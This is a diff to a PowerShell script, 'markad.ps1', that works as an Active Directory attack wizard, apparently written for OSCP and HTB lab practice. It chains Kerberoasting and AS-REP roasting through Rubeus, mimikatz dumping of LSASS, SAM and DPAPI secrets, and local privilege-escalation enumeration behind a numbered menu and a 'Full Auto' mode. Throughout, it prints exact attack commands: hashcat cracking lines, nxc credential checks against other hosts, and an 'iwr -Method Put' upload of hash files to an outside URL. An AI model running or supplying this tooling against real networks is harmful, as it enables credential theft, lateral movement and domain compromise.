@@ -1,30 +1,31 @@
 <#
-    markad.ps1  --  one-stop AD attack wizard: Kerberoast, AS-REP roast, creds, then "what's next"
+    markad.ps1  --  one-stop AD attack wizard: numbered menu, Full Auto chain, "what's next"
     Orchestrates markroast (Kerberoasting + AS-REP roasting), markkatz
-    (LSASS/SAM/DPAPI via mimikatz), and markpeas-win (local privesc) into a
-    single guided walkthrough instead of running each tool by hand and
-    stitching the results together yourself. Every dead end -- missing tool,
-    not elevated, nothing found -- gets a plain-English reason and the exact
-    next command to run, so you are never stuck reading a stack trace.
+    (LSASS/SAM/DPAPI via mimikatz), and markpeas-win (local privesc) behind a
+    single numbered menu -- pick [1] Full Auto to chain everything, or run
+    any step on its own. Tracks what's been run, cracked, and dumped across
+    the session and suggests the next move each time the menu redraws,
+    instead of you re-deriving it from scattered output.
 
         Authorized security testing / OSCP / HTB lab use only.
 
     Usage:
-        powershell -ep bypass -f markad.ps1                       # guided walkthrough, asks before each step
-        powershell -ep bypass -f markad.ps1 -Auto -Wordlist rockyou.txt
+        powershell -ep bypass -f markad.ps1                       # numbered menu
+        powershell -ep bypass -f markad.ps1 -Wizard                # force the menu even if auto-detected non-interactive
+        powershell -ep bypass -f markad.ps1 -Auto -Wordlist rockyou.txt   # Full Auto chain, no menu, no prompts
         powershell -ep bypass -f markad.ps1 -RubeusPath C:\Tools\Rubeus.exe -MimikatzPath C:\Tools\mimikatz\x64\mimikatz.exe
-        powershell -ep bypass -f markad.ps1 -Man                 # print the manual commands, run nothing
+        powershell -ep bypass -f markad.ps1 -Man                   # print the manual commands, run nothing
 
     Expects markroast.ps1, markkatz.ps1, and markpeas-win.ps1 either next to
     this script, or at the sibling toolkit layout ..\markroast\markroast.ps1,
     ..\markkatz\markkatz.ps1, ..\markpeas-win\markpeas-win.ps1. Override with
     -RoastScript / -KatzScript / -PeasScript if they live elsewhere.
     markpeas-win is optional -- markad still runs fully without it, just
-    without the auto-offer to run it when Step 2 finds you're not admin.
+    tells you it's missing when [5]/Full Auto would have offered it.
 
-    Note: PowerShell flags use a single dash (-Man), not double-dash (--man)
-    like Linux CLI tools -- a double-dash flag is silently ignored rather
-    than erroring, which looks like the flag did nothing.
+    Note: PowerShell flags use a single dash (-Wizard, -Man), not double-dash
+    (--wizard, --man) like Linux CLI tools -- a double-dash flag is silently
+    ignored rather than erroring, which looks like it did nothing.
 #>
 
 [CmdletBinding()]
@@ -35,6 +36,7 @@ param(
     [string]$KatzScript = "",
     [string]$PeasScript = "",
     [switch]$Auto,
+    [switch]$Wizard,
     [switch]$Man,
     [switch]$NoColor,
     [string]$Wordlist,
@@ -57,9 +59,9 @@ function Section($t) {
     Write-Host ""
     Write-Host (MAG ("##### " + $t + " " + ("#" * [Math]::Max(2, 55 - $t.Length))))
 }
-function Step($n, $total, $t) {
+function Step($t) {
     Write-Host ""
-    Write-Host (CYN "== Step $n/$total : $t ==")
+    Write-Host (CYN "== $t ==")
 }
 
 $Interactive = (-not $Auto) -and ([Environment]::UserInteractive) -and (-not [Console]::IsInputRedirected)
@@ -69,30 +71,6 @@ function Confirm($prompt, $defaultYes = $true) {
     $ans = Read-Host "  $prompt $suffix"
     if (-not $ans) { return $defaultYes }
     return $ans -match '^[Yy]'
-}
-
-# Shared by both the Kerberoast and AS-REP roast passes -- reads markroast's
-# JSON back and folds cracked/uncracked accounts into the script-scoped
-# tracking so the final summary sees both roast types together.
-function Merge-RoastResult($jsonPath) {
-    if (-not (Test-Path $jsonPath)) { return }
-    try {
-        $result = Get-Content -Raw $jsonPath | ConvertFrom-Json
-        $roastAccounts = @($result.Accounts)
-        $script:crackedAccounts += @($roastAccounts | Where-Object CrackedPassword)
-        $uncracked = @($roastAccounts | Where-Object { -not $_.CrackedPassword -and $_.HashcatMode })
-        foreach ($mode in ($uncracked | Select-Object -ExpandProperty HashcatMode -Unique)) {
-            $modeKey = "$mode"
-            $file = $null
-            if ($result.ModeFiles.PSObject.Properties[$modeKey]) { $file = $result.ModeFiles.$modeKey }
-            $script:uncrackedByMode[$modeKey] = [pscustomobject]@{
-                File  = $file
-                Count = ($uncracked | Where-Object HashcatMode -eq $mode).Count
-            }
-        }
-    } catch {
-        Write-Host (YEL "  [i] Couldn't parse $jsonPath back -- continuing without that context.")
-    }
 }
 
 # ---------------------------------------------------------- resolve scripts ---
@@ -109,7 +87,7 @@ function Resolve-Sibling($explicit, $name, $siblingFolder) {
     return $null
 }
 
-Write-Host (MAG "  ==== markad :: one-stop AD attack wizard (roast -> creds -> next) ====")
+Write-Host (MAG "  ==== markad :: one-stop AD attack wizard ====")
 
 $whoami = "$env:USERDOMAIN\$env:USERNAME"
 $isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).`
@@ -138,8 +116,8 @@ if (-not $RoastScript -and -not $KatzScript) {
 }
 
 # =============================================================== -Man MODE ====
-# Prints the exact literal commands the auto flow would run -- nothing here
-# actually executes. Useful for the exam/report, for learning the manual
+# Prints the exact literal commands the Full Auto chain would run -- nothing
+# here actually executes. Useful for the exam/report, for learning the manual
 # technique, or when you'd rather type each step yourself and see the raw
 # tool output directly instead of markad's reformatted version.
 if ($Man) {
@@ -153,13 +131,12 @@ if ($Man) {
     }
 
     Write-Host ""
-    Write-Host (CYN "-- Step 1: Kerberoasting (any domain user, no admin needed) --")
+    Write-Host (CYN "-- Kerberoasting (any domain user, no admin needed) --")
     Write-Host "  # recon first -- no tickets requested yet"
     Write-Host "  $rp kerberoast /stats"
     Write-Host ""
     Write-Host "  # request + dump tickets for every Kerberoastable account, one line per hash"
     Write-Host "  $rp kerberoast /nowrap"
-    Write-Host ""
     Write-Host ""
     Write-Host (CYN "-- AS-REP roasting (no valid creds needed at all, just usernames) --")
     Write-Host "  $rp asreproast /format:hashcat /nowrap"
@@ -185,7 +162,7 @@ if ($Man) {
     Write-Host "  hashcat -m 18200 $hashBase.m18200.txt /usr/share/wordlists/rockyou.txt --potfile-path asrep.pot --quiet"
     Write-Host "  hashcat -m 19700 $hashBase.m19700.txt /usr/share/wordlists/rockyou.txt --potfile-path roast_aes.pot --quiet"
     Write-Host ""
-    Write-Host (CYN "-- Step 2: Credential dumping -- needs local admin, run FROM an elevated prompt --")
+    Write-Host (CYN "-- Credential dumping -- needs local admin, run FROM an elevated prompt --")
     Write-Host "  $mp `"privilege::debug`" `"sekurlsa::logonpasswords`" `"lsadump::sam`" `"sekurlsa::dpapi`" `"exit`""
     Write-Host (DIM "  If this errors with 'Access is denied' / RtlAdjustPrivilege, you are not local admin yet.")
     Write-Host ""
@@ -200,18 +177,44 @@ if ($Man) {
     exit 0
 }
 
+# ================================================================== STATE =====
 $roastJson = Join-Path $OutDir "markad_roast.json"
 $asrepJson = Join-Path $OutDir "markad_asrep.json"
 $katzJson  = Join-Path $OutDir "markad_katz.json"
-$crackedAccounts = @()
-$uncrackedByMode = @{}
-$roastRan = $false
-$katzRan = $false
-$katzHits = 0
+$script:crackedAccounts = @()
+$script:uncrackedByMode = @{}
+$script:katzHits = 0
+$script:ran = @{ roast = $false; asrep = $false; creds = $false; peas = $false }
 
-# ============================================================ STEP 1: ROAST ===
-if ($RoastScript) {
-    Step 1 2 "Kerberoasting (works as ANY domain user -- no admin needed)"
+# Shared by both the Kerberoast and AS-REP roast passes -- reads markroast's
+# JSON back and folds cracked/uncracked accounts into the script-scoped
+# tracking so the menu, suggestions, and final summary see both roast types
+# together regardless of which order they were run in.
+function Merge-RoastResult($jsonPath) {
+    if (-not (Test-Path $jsonPath)) { return }
+    try {
+        $result = Get-Content -Raw $jsonPath | ConvertFrom-Json
+        $roastAccounts = @($result.Accounts)
+        $script:crackedAccounts += @($roastAccounts | Where-Object CrackedPassword)
+        $uncracked = @($roastAccounts | Where-Object { -not $_.CrackedPassword -and $_.HashcatMode })
+        foreach ($mode in ($uncracked | Select-Object -ExpandProperty HashcatMode -Unique)) {
+            $modeKey = "$mode"
+            $file = $null
+            if ($result.ModeFiles.PSObject.Properties[$modeKey]) { $file = $result.ModeFiles.$modeKey }
+            $script:uncrackedByMode[$modeKey] = [pscustomobject]@{
+                File  = $file
+                Count = ($uncracked | Where-Object HashcatMode -eq $mode).Count
+            }
+        }
+    } catch {
+        Write-Host (YEL "  [i] Couldn't parse $jsonPath back -- continuing without that context.")
+    }
+}
+
+# =============================================================== STEP FUNCS ===
+function Invoke-KerberoastStep {
+    if (-not $RoastScript) { return }
+    Step "Kerberoasting (works as ANY domain user -- no admin needed)"
     Write-Host (DIM "  Running quiet recon first: no tickets requested yet.")
 
     # Hashtable splatting (@hashtable), NOT array splatting (@array): an array
@@ -236,10 +239,11 @@ if ($RoastScript) {
 
     if ($statsExit -ne 0) {
         Write-Host (YEL "  [!] Stats pass failed or found nothing -- check the Rubeus path/output above.")
-        Write-Host (DIM "      No SPN accounts doesn't mean no Kerberoasting path: also try AS-REP roasting")
-        Write-Host (DIM "      (accounts with DontRequirePreauth) with: Rubeus.exe asreproast /format:hashcat")
-    } elseif (Confirm "Proceed to request + crack tickets for all Kerberoastable accounts?") {
-        $roastRan = $true
+        Write-Host (DIM "      No SPN accounts doesn't mean no Kerberoasting path: also try [3] AS-REP roasting.")
+        return
+    }
+    if (Confirm "Proceed to request + crack tickets for all Kerberoastable accounts?") {
+        $script:ran.roast = $true
         $roastFull = $roastCommon.Clone()
         $roastFull.Scope = "all"
         $roastFull.Json = $roastJson
@@ -253,12 +257,18 @@ if ($RoastScript) {
     } else {
         Write-Host (DIM "  Skipped full roast. Re-run any time: powershell -ep bypass -f `"$RoastScript`" -Scope all -Wordlist <wordlist>")
     }
+}
 
-    # AS-REP roasting is a different attack surface (DontRequirePreauth
-    # accounts, no valid credentials needed at all) -- worth trying even when
-    # Kerberoasting above found nothing, so it's offered unconditionally
-    # rather than only as a fallback.
-    if (Confirm "Also try AS-REP roasting (no valid creds needed at all, just usernames)?") {
+function Invoke-AsrepStep {
+    if (-not $RoastScript) { return }
+    Step "AS-REP roasting (no valid creds needed at all, just usernames)"
+    $roastCommon = @{}
+    if ($RubeusPath) { $roastCommon.RubeusPath = $RubeusPath }
+    if ($NoColor)    { $roastCommon.NoColor = $true }
+    if ($UploadUrl)  { $roastCommon.UploadUrl = $UploadUrl }
+
+    if (Confirm "Try AS-REP roasting now?") {
+        $script:ran.asrep = $true
         $asrepArgs = $roastCommon.Clone()
         $asrepArgs.Scope = "asrep"
         $asrepArgs.Json = $asrepJson
@@ -274,115 +284,186 @@ if ($RoastScript) {
     }
 }
 
-# ============================================================ STEP 2: CREDS ===
-if ($KatzScript) {
-    Step 2 2 "Credential dumping -- LSASS / SAM / DPAPI (needs local admin)"
+function Invoke-CredsStep {
+    if (-not $KatzScript) { return }
+    Step "Credential dumping -- LSASS / SAM / DPAPI (needs local admin)"
 
     if (-not $isAdmin) {
         Write-Host (YEL "  [!] Not elevated -- mimikatz's sekurlsa/lsadump need SeDebugPrivilege as local admin, so skipping markkatz for now.")
         Write-Host ""
-        if ($crackedAccounts.Count -gt 0) {
-            Write-Host (GRN "  Good news: Kerberoasting already cracked $($crackedAccounts.Count) password(s). Use them:")
-            foreach ($a in $crackedAccounts) {
+        if ($script:crackedAccounts.Count -gt 0) {
+            Write-Host (GRN "  Good news: you already have $($script:crackedAccounts.Count) cracked password(s) from roasting. Use them:")
+            foreach ($a in $script:crackedAccounts) {
                 Write-Host "    * $($a.SamAccountName) : $($a.CrackedPassword)"
                 Write-Host "      $(DIM "-> check if this account is local admin here: nxc smb 127.0.0.1 -u $($a.SamAccountName) -p '$($a.CrackedPassword)' --local-auth")"
                 Write-Host "      $(DIM "-> or on other hosts: nxc smb <targets> -u $($a.SamAccountName) -p '$($a.CrackedPassword)'")"
             }
             Write-Host ""
             Write-Host (DIM "  If one of those turns out to be local admin, re-run this wizard from an elevated prompt as that user")
-            Write-Host (DIM "  (runas /user:$env:USERDOMAIN\<user> powershell, or a fresh RDP session), and Step 2 will run for real.")
+            Write-Host (DIM "  (runas /user:$env:USERDOMAIN\<user> powershell, or a fresh RDP session), and this step will run for real.")
         } else {
-            Write-Host (DIM "  No cracked creds yet either. Next moves, cheapest first:")
-            Write-Host "    1. $(DIM "whoami /priv   -- look for SeImpersonate/SeBackup/SeDebug etc.")"
-            Write-Host "    2. $(DIM "Local privesc enumeration (markpeas-win.ps1) -- see below.")"
-            if ($roastRan -and $uncrackedByMode.Count -gt 0) {
-                Write-Host "    3. $(DIM "Nothing cracked yet from Step 1 -- crack these on your attacker box (see final summary below for exact commands).")"
-            } elseif ($roastRan) {
-                Write-Host "    3. $(DIM "Nothing cracked yet from Step 1 -- markroast already printed the exact transfer/crack command above, since hashcat is rarely on the target itself.")"
-            } else {
-                Write-Host "    3. $(DIM "Re-run Step 1 with -Wordlist <path> if hashcat IS on this box, otherwise it'll tell you how to transfer the hashes off-target.")"
-            }
+            Write-Host (DIM "  No cracked creds yet either. Try [2]/[3] roasting first, or [5] local privesc.")
         }
+        return
+    }
 
-        Write-Host ""
-        if ($PeasScript) {
-            if (Confirm "Run markpeas-win.ps1 now for local privesc enumeration?") {
-                try {
-                    $peasSplat = @{}
-                    if ($NoColor) { $peasSplat.NoColor = $true }
-                    & $PeasScript @peasSplat
-                } catch {
-                    Write-Host (RED "  [x] markpeas-win threw an error: $($_.Exception.Message)")
-                    Write-Host (DIM "      Try running it directly: powershell -ep bypass -f `"$PeasScript`"")
-                }
-            } else {
-                Write-Host (DIM "  Skipped. Re-run any time: powershell -ep bypass -f `"$PeasScript`"")
-            }
-        } else {
-            Write-Host (YEL "  [i] markpeas-win.ps1 not found next to this script or at ..\markpeas-win\markpeas-win.ps1.")
-            Write-Host (DIM "      Pass -PeasScript <path> if you have it, or fetch it separately for local privesc enumeration.")
+    $script:ran.creds = $true
+    $katzSplat = @{ Module = "all"; Json = $katzJson }
+    if ($MimikatzPath) { $katzSplat.MimikatzPath = $MimikatzPath }
+    if ($NoColor)      { $katzSplat.NoColor = $true }
+    if ($UploadUrl)    { $katzSplat.UploadUrl = $UploadUrl }
+    if ($Wordlist)     { $katzSplat.Wordlist = $Wordlist }
+    try {
+        & $KatzScript @katzSplat -Auto
+    } catch {
+        Write-Host (RED "  [x] markkatz threw an error: $($_.Exception.Message)")
+        Write-Host (DIM "      Try running it directly to see the full error: powershell -ep bypass -f `"$KatzScript`" -Wizard")
+    }
+    if (Test-Path $katzJson) {
+        try {
+            $katzResult = Get-Content -Raw $katzJson | ConvertFrom-Json
+            $script:katzHits = @($katzResult.lsass | Where-Object { $_.NTLM -or $_.Cleartext }).Count +
+                        @($katzResult.sam).Count + @($katzResult.dpapi).Count
+        } catch {
+            Write-Host (YEL "  [i] Couldn't parse $katzJson back -- see markkatz's own output above for results.")
+        }
+    }
+}
+
+function Invoke-PrivescStep {
+    Step "Local privilege escalation enumeration (markpeas-win)"
+    if ($isAdmin) {
+        Write-Host (DIM "  Already elevated -- skipping local privesc enumeration.")
+        return
+    }
+    if (-not $PeasScript) {
+        Write-Host (YEL "  [i] markpeas-win.ps1 not found next to this script or at ..\markpeas-win\markpeas-win.ps1.")
+        Write-Host (DIM "      Pass -PeasScript <path> if you have it, or fetch it separately.")
+        return
+    }
+    if (Confirm "Run markpeas-win.ps1 now for local privesc enumeration?") {
+        $script:ran.peas = $true
+        try {
+            $peasSplat = @{}
+            if ($NoColor) { $peasSplat.NoColor = $true }
+            & $PeasScript @peasSplat
+        } catch {
+            Write-Host (RED "  [x] markpeas-win threw an error: $($_.Exception.Message)")
+            Write-Host (DIM "      Try running it directly: powershell -ep bypass -f `"$PeasScript`"")
         }
     } else {
-        $katzRan = $true
-        $katzSplat = @{ Module = "all"; Json = $katzJson }
-        if ($MimikatzPath) { $katzSplat.MimikatzPath = $MimikatzPath }
-        if ($NoColor)      { $katzSplat.NoColor = $true }
-        if ($UploadUrl)    { $katzSplat.UploadUrl = $UploadUrl }
-        if ($Wordlist)     { $katzSplat.Wordlist = $Wordlist }
-        try {
-            & $KatzScript @katzSplat -Auto
-        } catch {
-            Write-Host (RED "  [x] markkatz threw an error: $($_.Exception.Message)")
-            Write-Host (DIM "      Try running it directly to see the full error: powershell -ep bypass -f `"$KatzScript`" -Wizard")
-        }
-        if (Test-Path $katzJson) {
-            try {
-                $katzResult = Get-Content -Raw $katzJson | ConvertFrom-Json
-                $katzHits = @($katzResult.lsass | Where-Object { $_.NTLM -or $_.Cleartext }).Count +
-                            @($katzResult.sam).Count + @($katzResult.dpapi).Count
-            } catch {
-                Write-Host (YEL "  [i] Couldn't parse $katzJson back -- see markkatz's own output above for results.")
-            }
-        }
+        Write-Host (DIM "  Skipped. Re-run any time: powershell -ep bypass -f `"$PeasScript`"")
     }
 }
 
-# ================================================================== SUMMARY ===
-Section "markad Summary"
-if ($roastRan) {
-    Write-Host "  Kerberoasting : $($crackedAccounts.Count) password(s) cracked"
-} else {
-    Write-Host "  Kerberoasting : not run to completion (see Step 1 above)"
-}
-if ($katzRan) {
-    Write-Host "  Cred dumping  : $katzHits item(s) recovered"
-} elseif (-not $isAdmin) {
-    Write-Host "  Cred dumping  : skipped (not elevated)"
-} else {
-    Write-Host "  Cred dumping  : not run (markkatz.ps1 unavailable)"
-}
+# ============================================================ FINAL SUMMARY ===
+function Show-Summary {
+    Section "markad Summary"
+    if ($script:ran.roast -or $script:ran.asrep) {
+        Write-Host "  Roasting      : $($script:crackedAccounts.Count) password(s) cracked (Kerberoast + AS-REP combined)"
+    } else {
+        Write-Host "  Roasting      : not run yet"
+    }
+    if ($script:ran.creds) {
+        Write-Host "  Cred dumping  : $($script:katzHits) item(s) recovered"
+    } elseif (-not $isAdmin) {
+        Write-Host "  Cred dumping  : skipped (not elevated)"
+    } else {
+        Write-Host "  Cred dumping  : not run"
+    }
+    Write-Host "  Local privesc : $(if ($script:ran.peas) { 'ran' } elseif ($isAdmin) { 'skipped (already elevated)' } else { 'not run' })"
 
-if ($uncrackedByMode.Count -gt 0) {
+    if ($script:uncrackedByMode.Count -gt 0) {
+        Write-Host ""
+        Write-Host (YEL "  Uncracked hashes -- exact next commands:")
+        foreach ($modeKey in $script:uncrackedByMode.Keys) {
+            $entry = $script:uncrackedByMode[$modeKey]
+            if ($entry.File) {
+                if ($UploadUrl) {
+                    Write-Host "    $(DIM "-> iwr -Method Put -InFile $($entry.File) -Uri $UploadUrl/$($entry.File)")"
+                } else {
+                    Write-Host "    $(DIM "-> transfer $($entry.File) off-target, then: hashcat -m $modeKey $($entry.File) <wordlist>")"
+                }
+            }
+        }
+    }
+
     Write-Host ""
-    Write-Host (YEL "  Uncracked Kerberoast hashes -- exact next commands:")
-    foreach ($modeKey in $uncrackedByMode.Keys) {
-        $entry = $uncrackedByMode[$modeKey]
-        if ($entry.File) {
-            if ($UploadUrl) {
-                Write-Host "    $(DIM "-> iwr -Method Put -InFile $($entry.File) -Uri $UploadUrl/$($entry.File)")"
-            } else {
-                Write-Host "    $(DIM "-> transfer $($entry.File) off-target, then: hashcat -m $modeKey $($entry.File) <wordlist>")"
-            }
-        }
+    if ($script:crackedAccounts.Count -eq 0 -and $script:katzHits -eq 0) {
+        Write-Host (DIM "  Nothing usable recovered this pass. If roasting ran without -Wordlist,")
+        Write-Host (DIM "  re-run with -Wordlist <path> to actually crack what was found.")
+    } else {
+        Write-Host (GRN "  You have usable credentials -- loot them into your report before moving laterally.")
     }
+    Write-Host ""
+    Write-Host (DIM "  markad done.")
 }
 
-Write-Host ""
-if ($crackedAccounts.Count -eq 0 -and $katzHits -eq 0) {
-    Write-Host (DIM "  Nothing usable recovered this pass. If Step 1 was skipped or ran without -Wordlist,")
-    Write-Host (DIM "  re-run with -Wordlist <path> to actually crack what Kerberoasting found.")
-} else {
-    Write-Host (GRN "  You have usable credentials -- loot them into your report before moving laterally.")
+# ============================================================== SUGGESTIONS ===
+# Simplified relative of LFIRecon's wizard suggestion engine: one line, most
+# useful action first, based on what's actually happened this session.
+function Get-Suggestion {
+    if (-not $script:ran.roast) { return "[2] Kerberoast first -- free info, no admin needed" }
+    if (-not $script:ran.asrep) { return "[3] AS-REP roast -- cheap complementary check, no creds needed at all" }
+    if ($script:crackedAccounts.Count -gt 0 -and -not $isAdmin) {
+        return "test your cracked creds for local admin (nxc smb <target> -u <user> -p '<pass>'), or try [5] Local privesc"
+    }
+    if ($isAdmin -and -not $script:ran.creds) { return "[4] Credential dump -- you're admin, pull LSASS/SAM/DPAPI now" }
+    if (-not $isAdmin -and -not $script:ran.peas) { return "[5] Local privesc -- nothing cracked yet, enumerate for an escalation path" }
+    if ($script:uncrackedByMode.Count -gt 0) { return "crack the uncracked hashes off-target -- see [0] summary for exact commands" }
+    return "all steps done -- [0] for the final summary"
 }
-Write-Host ""
-Write-Host (DIM "  markad done.")
+
+# =================================================================== MENU =====
+function Show-Menu {
+    Write-Host ""
+    Write-Host (MAG "  ==== markad :: main menu ====")
+    $m1 = ""
+    $m2 = if ($script:ran.roast) { GRN " [done]" } else { "" }
+    $m3 = if ($script:ran.asrep) { GRN " [done]" } else { "" }
+    $m4 = if ($script:ran.creds) { GRN " [done]" } elseif (-not $isAdmin) { DIM " [needs admin]" } else { "" }
+    $m5 = if ($script:ran.peas)  { GRN " [done]" } elseif ($isAdmin) { DIM " [not needed, already admin]" } else { "" }
+    Write-Host "    [1] Full Auto        - Kerberoast -> AS-REP -> creds (if admin) -> privesc, chained$m1"
+    Write-Host "    [2] Kerberoast only  - SPN accounts, any domain user$m2"
+    Write-Host "    [3] AS-REP roast     - DontRequirePreauth, no creds needed at all$m3"
+    Write-Host "    [4] Credential dump  - LSASS/SAM/DPAPI via mimikatz, needs local admin$m4"
+    Write-Host "    [5] Local privesc    - markpeas-win.ps1 enumeration$m5"
+    Write-Host "    [0] Summary + exit"
+    Write-Host ""
+    Write-Host (YEL "  Suggested next: $(Get-Suggestion)")
+}
+
+function Invoke-FullAuto {
+    Invoke-KerberoastStep
+    Invoke-AsrepStep
+    Invoke-CredsStep
+    Invoke-PrivescStep
+}
+
+# ==================================================================== MAIN ====
+if (-not $Wizard -and ($Auto -or -not $Interactive)) {
+    # Non-interactive: run the whole chain once, no menu, Confirm() defaults
+    # to yes at every gate. This is the path already exercised live against
+    # a real HTB Academy target.
+    Invoke-FullAuto
+    Show-Summary
+} else {
+    # Interactive (or -Wizard forced): numbered menu, loops until [0]/exit,
+    # redrawing the ✓/needs-admin markers and suggestion each time.
+    while ($true) {
+        Show-Menu
+        $choice = Read-Host "  select"
+        $exit = $false
+        switch ($choice) {
+            "1" { Invoke-FullAuto }
+            "2" { Invoke-KerberoastStep }
+            "3" { Invoke-AsrepStep }
+            "4" { Invoke-CredsStep }
+            "5" { Invoke-PrivescStep }
+            { $_ -in @("0", "q", "quit", "exit", "") } { $exit = $true }
+            default { Write-Host (RED "  [!] invalid option -- pick 0-5") }
+        }
+        if ($exit) { break }
+    }
+    Show-Summary
+}
